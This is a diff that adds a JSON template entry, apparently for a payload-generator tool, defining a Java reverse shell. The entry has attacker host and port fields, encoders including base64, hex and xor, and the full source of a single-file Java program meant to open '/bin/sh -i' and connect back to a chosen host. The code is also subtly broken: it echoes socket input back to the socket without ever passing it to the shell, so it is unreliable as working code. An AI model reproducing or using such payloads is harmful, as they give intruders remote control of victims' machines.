@@ -1,0 +1,38 @@
+{
+  "id": "revshell.java",
+  "category": "revshell",
+  "name": "Java reverse shell",
+  "description": "Single-file source; run with: java Rev.java (Java 11+) or javac Rev.java && java Rev.",
+  "fields": [
+    {
+      "name": "lhost",
+      "type": "ip",
+      "label": "LHOST",
+      "default": "0.0.0.0"
+    },
+    {
+      "name": "lport",
+      "type": "port",
+      "label": "LPORT",
+      "default": "4444"
+    }
+  ],
+  "template": "import java.io.*;\nimport java.net.*;\npublic class Rev {\n  public static void main(String[] a) throws Exception {\n    Process p = new ProcessBuilder(\"/bin/sh\", \"-i\").redirectErrorStream(true).start();\n    Socket s = new Socket(\"{{lhost}}\", {{lport}});\n    BufferedReader in = new BufferedReader(new InputStreamReader(s.getInputStream()));\n    PrintWriter out = new PrintWriter(s.getOutputStream());\n    BufferedReader sh = new BufferedReader(new InputStreamReader(p.getInputStream()));\n    String c;\n    while ((c = in.readLine()) != null) { out.println(c); out.flush(); }\n  }\n}",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor",
+    "uppercase",
+    "lowercase"
+  ],
+  "escapeContext": "shell",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
